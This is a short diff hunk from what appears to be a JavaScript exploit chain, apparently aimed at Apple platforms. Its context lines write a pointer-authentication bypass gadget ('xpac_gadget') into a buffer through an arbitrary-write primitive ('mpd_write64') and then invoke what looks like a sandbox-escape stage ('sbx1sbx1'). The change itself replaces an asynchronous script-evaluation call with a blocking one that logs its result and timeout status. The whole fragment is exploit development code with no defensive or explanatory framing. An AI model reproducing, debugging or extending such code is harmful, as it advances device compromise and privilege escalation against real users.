@@ -6892,8 +6892,8 @@
     LOG(`xpac_gadget:${xpac_gadget.hex()}`);
     mpd_write64(new_func_offsets_buffer + idx * 0x8n, xpac_gadget);
     idx += 0x1n;
-    mpd_evaluateScript_nowait_exit(ctx, pe_main_cfstring);
-    LOG("[MPD] pe_main evaluateScript fired (nowait_exit), waiting for results...");
+    let _pe_main_ret = mpd_evaluateScript(ctx, pe_main_cfstring);
+    LOG("[MPD] pe_main evaluateScript returned, ret=0x" + _pe_main_ret.toString(16) + " timed_out=" + (_pe_main_ret === MPD_FCALL_TIMED_OUT));
   }
   sbx1sbx1_interval = Date.now();
   let sbx1sbx1_succeeded = sbx1sbx1();
